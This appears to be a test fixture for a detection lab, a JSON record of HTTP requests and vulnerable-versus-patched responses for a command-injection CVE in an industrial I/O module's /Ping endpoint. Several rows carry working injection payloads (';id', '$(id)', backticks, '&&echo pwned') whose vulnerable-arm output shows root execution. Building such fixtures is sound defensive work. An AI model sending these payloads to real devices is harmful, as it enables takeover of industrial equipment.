@@ -1,0 +1,652 @@
+{
+ "arm": "vuln",
+ "cve": "CVE-2026-128802",
+ "product": "u-7526m_firmware",
+ "entry_sha256": "be0628f5168981db15003bf29765aa36ee0eecb6fb8ced61961c8ef52230d777",
+ "app_sha256": "3eba0bb9e2b340f261a28c1288f3b231330b3b1ffa7edd7affd74bcf8821c2e8",
+ "flags": {
+  "version": "16.0.0.0",
+  "app_name": "U-7526M",
+  "fixed_by": null,
+  "parameter_escaping": false,
+  "note": "inside the advisory's affected range `0 < 16.0.3.0`; the vendor's last release before the fix (release note 2026-07-31), so it is the build the CVE ran on"
+ },
+ "reference": {
+  "method": "GET",
+  "target": "/Ping?host=x%3Bid",
+  "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+  "source": "the request the ledger grades; the function is quoted from the CVE record and from ref/vendor-release-note.txt line 03, the path and parameter spelling are gen_store_entry.PROVENANCE['endpoint_path'] and ['host_parameter']"
+ },
+ "routes": [
+  {
+   "method": "GET",
+   "target": "/Ping",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the endpoint with no parameter at all: the handler's own usage error (`host` is required), identical on both arms, and the row the store's `/Ping` fixture comes from besides the POST rows",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"message\":\"host is required\",\"status\":\"error\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"message\":\"host is required\",\"status\":\"error\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"message\":\"host is required\",\"status\":\"error\"}",
+   "response_sha256": "a5e0850920e69780ff2a69a44438d4e7b70d8605cfee07c28ad3a28a3403d332"
+  },
+  {
+   "method": "GET",
+   "target": "/Ping?host=10.30.1.1",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the clean call: the same endpoint with a value that carries no metacharacter, so the two arms differ only by the quoting - the row that proves this entry's rule fires on ordinary use of the endpoint, not only on attacks",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 10.30.1.1\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping '10.30.1.1'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping 10.30.1.1\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+   "response_sha256": "9d2fa032784d4cacda7391b11952b0809370ed55dc7b1f0501877a181ac8d0f2"
+  },
+  {
+   "method": "GET",
+   "target": "/Ping?host=x%3Bid",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the graded request: the value `x;id` percent-encoded, so the `;` reaches the handler and not a proxy's query parser",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x;id'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x;id\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "e27b23af9eb2fa0b2f1d96a58d8bfcfd204251c64a6cf00e793c0bb682ed2597"
+  },
+  {
+   "method": "GET",
+   "target": "/Ping?host=x;id",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the same payload with a literal `;` in the query (the spelling an attacker types when nothing re-encodes it)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x;id'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x;id\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "e27b23af9eb2fa0b2f1d96a58d8bfcfd204251c64a6cf00e793c0bb682ed2597"
+  },
+  {
+   "method": "GET",
+   "target": "/Ping?host=%24%28id%29",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "command substitution, percent-encoded: the value becomes the output of `id` before the program runs",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping $(id)\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping '$(id)'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping $(id)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping $(id)\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "cef4823971a517bcbe6872e5960b95a9db30456a6da031feea46e7d41f8f4bc9"
+  },
+  {
+   "method": "GET",
+   "target": "/Ping?host=$(id)",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the same substitution unencoded",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping $(id)\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping '$(id)'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping $(id)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping $(id)\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "cef4823971a517bcbe6872e5960b95a9db30456a6da031feea46e7d41f8f4bc9"
+  },
+  {
+   "method": "GET",
+   "target": "/Ping?host=x%60id%60",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "backtick substitution on a prefixed value (`x`id`), the other spelling of the same injection class",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x`id`\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping xuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x`id`'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x`id`\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x`id`\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping xuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "8a86629637c4e4213cbce97101d3517cadc8a6b40ba4ac0d2ef2f527f60e1fc6"
+  },
+  {
+   "method": "GET",
+   "target": "/Ping?host=x%26%26echo%20pwned",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the portable payload: `&&echo pwned` prints bytes that follow from the command line alone, so this row proves execution on a developer host as well as in the image (lab/trendnet-155980's `echo` row is the precedent)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x&&echo pwned\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\npwned\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x&&echo pwned'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x&&echo pwned\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x&&echo pwned\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\npwned\\n\",\"status\":\"ok\"}",
+   "response_sha256": "044ebf3c8c0ba6e7a1ac72a2f71f60635f0f8428e0e9674c70285650ccd1c2f6"
+  },
+  {
+   "method": "GET",
+   "target": "/ping?host=x;id",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the lowercase spelling of the path: the gateway ASCII-folds the target before it prefix-matches (bin/render-gateway-detection.py's fold_uri), so `/ping` is what the policy holds and `/Ping` is what the device answers - the fixture set has to carry the spelling it claims",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x;id'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x;id\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "e27b23af9eb2fa0b2f1d96a58d8bfcfd204251c64a6cf00e793c0bb682ed2597"
+  },
+  {
+   "method": "POST",
+   "target": "/Ping",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the form post the web UI's Tools page sends for the same function",
+   "body": "host=x%3Bid",
+   "content_type": "application/x-www-form-urlencoded; charset=utf-8",
+   "request_headers": {
+    "content-type": "application/x-www-form-urlencoded"
+   },
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 'x;id'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x;id\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping x;id\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping x\\nuid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "e27b23af9eb2fa0b2f1d96a58d8bfcfd204251c64a6cf00e793c0bb682ed2597"
+  },
+  {
+   "method": "POST",
+   "target": "/Ping",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the form post of a clean value",
+   "body": "host=10.30.1.1",
+   "content_type": "application/x-www-form-urlencoded; charset=utf-8",
+   "request_headers": {
+    "content-type": "application/x-www-form-urlencoded"
+   },
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping 10.30.1.1\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping '10.30.1.1'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping 10.30.1.1\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping 10.30.1.1\\n\",\"status\":\"ok\"}",
+   "response_sha256": "9d2fa032784d4cacda7391b11952b0809370ed55dc7b1f0501877a181ac8d0f2"
+  },
+  {
+   "method": "POST",
+   "target": "/Ping",
+   "variants": [
+    "ping_api_route"
+   ],
+   "note": "the form post of a command-substitution payload",
+   "body": "host=%24%28id%29",
+   "content_type": "application/x-www-form-urlencoded; charset=utf-8",
+   "request_headers": {
+    "content-type": "application/x-www-form-urlencoded"
+   },
+   "verifiable": false,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping $(id)\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"command\":\"WebAllCommand.sh ping '$(id)'\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping $(id)\\n\",\"status\":\"ok\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"command\":\"WebAllCommand.sh ping $(id)\",\"function\":\"ping\",\"output\":\"WebAllCommand.sh: ping uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\\n\",\"status\":\"ok\"}",
+   "response_sha256": "cef4823971a517bcbe6872e5960b95a9db30456a6da031feea46e7d41f8f4bc9"
+  },
+  {
+   "method": "GET",
+   "target": "/",
+   "variants": [],
+   "note": "the module's web UI shell (the sign-in page); the RESTful API routes above are what this CVE uses",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head><meta charset=\"utf-8\"><title>U-7526M</title></head>\n<body><h1>U-7526M</h1>\n<p>OPC UA I/O module web interface - firmware 16.0.0.0</p>\n<ul><li>Module Setting</li><li>I/O Setting</li><li>I/O Status</li><li>Tools</li></ul>\n</body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head><meta charset=\"utf-8\"><title>U-7526M</title></head>\n<body><h1>U-7526M</h1>\n<p>OPC UA I/O module web interface - firmware 16.0.0.0</p>\n<ul><li>Module Setting</li><li>I/O Setting</li><li>I/O Status</li><li>Tools</li></ul>\n</body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head><meta charset=\"utf-8\"><title>U-7526M</title></head>\n<body><h1>U-7526M</h1>\n<p>OPC UA I/O module web interface - firmware 16.0.0.0</p>\n<ul><li>Module Setting</li><li>I/O Setting</li><li>I/O Status</li><li>Tools</li></ul>\n</body></html>\n",
+   "response_sha256": "6e88ff08c7747c20865e9d9124a2c5c8ccdfc855f33ddee1988e4a5fa43ae4ce"
+  },
+  {
+   "method": "GET",
+   "target": "/favicon.ico",
+   "variants": [],
+   "note": "not shipped by this firmware: the web server's own 404 page, both arms",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+   "response_sha256": "11894402707de338e65fd020a2438f09c7c67e3768bcfbd0b97ea2ec683f8e9a"
+  },
+  {
+   "method": "GET",
+   "target": "/Tools",
+   "variants": [],
+   "note": "the Tools API endpoint (CVE-2026-128801's surface, whose own victim is lab/icpdas-128801): this vhost serves only the Ping function, so the answer here is the web server's 404",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+   "response_sha256": "11894402707de338e65fd020a2438f09c7c67e3768bcfbd0b97ea2ec683f8e9a"
+  },
+  {
+   "method": "GET",
+   "target": "/Tools?function=ping&value=x%3Bid",
+   "variants": [],
+   "note": "the sibling CVE-2026-128801 graded request - the same `ping` function reached through the Tools API instead of the Ping endpoint, and the negative control that keeps this entry's rule from spending its verdict on another CVE's path",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+   "response_sha256": "11894402707de338e65fd020a2438f09c7c67e3768bcfbd0b97ea2ec683f8e9a"
+  },
+  {
+   "method": "GET",
+   "target": "/AllVariableName",
+   "variants": [],
+   "note": "the I/O RESTful API (CVE-2026-128806's surface): the manual's `GET /AllVariableName`",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+   "response_sha256": "11894402707de338e65fd020a2438f09c7c67e3768bcfbd0b97ea2ec683f8e9a"
+  },
+  {
+   "method": "GET",
+   "target": "/VariableInformation?var0=U-7504M_DI.DI0",
+   "variants": [],
+   "note": "the I/O RESTful API (CVE-2026-128808's surface): the manual's `GET /VariableInformation?var0=...` spelling",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+   "response_sha256": "11894402707de338e65fd020a2438f09c7c67e3768bcfbd0b97ea2ec683f8e9a"
+  },
+  {
+   "method": "GET",
+   "target": "/Pings?host=x%3Bid",
+   "variants": [],
+   "note": "the near miss the regex is anchored against: the folded prefix `/ping` is a prefix of `/pings`, so this row is where the entry states the over-match it accepts (the same trade lab/trendnet-155980 states for `ezmesh_dpp_info_query`)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+   "response_sha256": "11894402707de338e65fd020a2438f09c7c67e3768bcfbd0b97ea2ec683f8e9a"
+  },
+  {
+   "method": "GET",
+   "target": "/SetHostname?name=u7526m",
+   "variants": [],
+   "note": "the SetHostname function (CVE-2026-128803's surface)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "verifiable": true,
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "ICP-DAS-U-7526M/16.0.0.0",
+    "cache-control": "no-store, no-cache, must-revalidate",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html><head><title>404 Not Found</title></head>\n<body><h1>404 Not Found</h1></body></html>\n",
+   "response_sha256": "11894402707de338e65fd020a2438f09c7c67e3768bcfbd0b97ea2ec683f8e9a"
+  }
+ ]
+}
